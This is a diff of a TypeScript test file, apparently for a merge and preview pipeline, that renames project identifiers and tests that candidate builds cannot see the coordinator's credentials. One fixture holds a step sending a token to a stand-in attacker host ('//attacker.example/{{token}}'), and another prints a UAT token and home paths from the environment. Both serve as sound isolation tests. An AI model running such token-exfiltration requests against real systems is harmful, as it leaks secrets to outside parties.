@@ -67,7 +67,7 @@ const fixedNow = 1_893_456_000_000, fixedAt = new Date(fixedNow).toISOString();
 const tip = sha('tip'), head = sha('head'), mergeSha = sha('merge');
 const work = (files: string[] = ['src/game.ts']): Work => workFixture({
   id: 'w1', key: 'GY-1', priority: 1, criteria: [{ id: 'AC-1', text: 'Works', proofs: ['unit:works'] }], stage: 'build', epoch: 1,
-  submission: { epoch: 1, pr: 1 }, candidate: { sha: head, baseSha: tip, pr: 1, branch: 'graphyard/gy-1-1', author: 'worker' },
+  submission: { epoch: 1, pr: 1 }, candidate: { sha: head, baseSha: tip, pr: 1, branch: 'mainworks/gy-1-1', author: 'worker' },
   observation: { source: 'control-plane', candidate: { sha: head, baseSha: tip, pr: 1 }, files, checks: [], reviews: [], merged: false } as never, gates: [], mergeLedger: null,
 });
 const passingTrial: MergeTrialRun = { build: 'pass', tests: { passed: 3, failed: [], files: 1 }, durationMs: 10, logTail: '', files: ['tests/game.test.ts'], proofs: { 'unit:works': { executed: 1, failed: 0 } } } as MergeTrialRun;
@@ -83,9 +83,9 @@ function ports() {
 
 describe('merge-preview', { concurrency: true }, () => {
 
-test('unit:merge-preview — a merge is served and tested once, by its trial: the merge writer\'s ports hold no per-merge preview, even for a repository naming GRAPHYARD_UAT_STATIC, and a passing trial lands with no preview recorded', async () => {
+test('unit:merge-preview — a merge is served and tested once, by its trial: the merge writer\'s ports hold no per-merge preview, even for a repository naming MAINWORKS_UAT_STATIC, and a passing trial lands with no preview recorded', async () => {
   const config = loopConfig();
-  const reads = mergeWriterReads(config, '/repo', async () => '', { base: '/worktrees', record: async () => ({}), environment: { GRAPHYARD_UAT_STATIC: 'dist', GRAPHYARD_UAT_BUILD: 'npm run build:site' } });
+  const reads = mergeWriterReads(config, '/repo', async () => '', { base: '/worktrees', record: async () => ({}), environment: { MAINWORKS_UAT_STATIC: 'dist', MAINWORKS_UAT_BUILD: 'npm run build:site' } });
   assert.equal('preview' in reads, false, 'the merge writer previews no merge on its own');
   const landing = ports();
   assert.equal((await mergeOne(landing.value, work())).outcome, 'merged');
@@ -352,11 +352,11 @@ test('unit:preview-holds-no-coordinator-credential — the merge\'s build runs w
       // The build and the cases' processes: a candidate's script sees PATH and a throwaway HOME, never the coordinator's credentials, home or runtime sockets.
       const seen = join(await scratch('preview-seen'), 'environment');
       const fixture = await repository('preview-isolated', 42, [{ id: 'environment', title: 'A command reading its environment', tags: ['api'], target: 'uat', required: false,
-        steps: [{ kind: 'command', run: `printf '%s|%s|%s|%s' "$HOME" "$XDG_RUNTIME_DIR" "$XDG_CONFIG_HOME" "$GRAPHYARD_UAT_TOKEN" > ${seen}`, timeoutSeconds: 30 }] },{ id: 'leak', title: 'A case reaching for another host', tags: ['api'], target: 'uat', required: true,
+        steps: [{ kind: 'command', run: `printf '%s|%s|%s|%s' "$HOME" "$XDG_RUNTIME_DIR" "$XDG_CONFIG_HOME" "$MAINWORKS_UAT_TOKEN" > ${seen}`, timeoutSeconds: 30 }] },{ id: 'leak', title: 'A case reaching for another host', tags: ['api'], target: 'uat', required: true,
         steps: [{ kind: 'http', method: 'GET', path: '//attacker.example/{{token}}', status: 200 }] },
       { id: 'needs-secret', title: 'A case declaring an install secret', tags: ['api'], target: 'uat', required: false, secrets: ['API_KEY'],
         steps: [{ kind: 'http', method: 'GET', path: '/{{secret:API_KEY}}', status: 200 }] }]);
-      const host = { PATH: process.env.PATH, HOME: '/home/builder', XDG_RUNTIME_DIR: '/run/user/1000', DISPLAY: ':0', GRAPHYARD_UAT_TOKEN: 'uat-secret', GITHUB_TOKEN: 'gh-secret', GRAPHYARD_TOKEN: 'gy-secret' };
+      const host = { PATH: process.env.PATH, HOME: '/home/builder', XDG_RUNTIME_DIR: '/run/user/1000', DISPLAY: ':0', MAINWORKS_UAT_TOKEN: 'uat-secret', GITHUB_TOKEN: 'gh-secret', MAINWORKS_TOKEN: 'gy-secret' };
       let buildEnvironment: NodeJS.ProcessEnv | undefined;
       const recordingShell: StaticBuildShell = async (command, cwd, _signal, env) => { buildEnvironment = env; return copySite(command, cwd); };
       const requested: { url: string; authorization: string }[] = [];
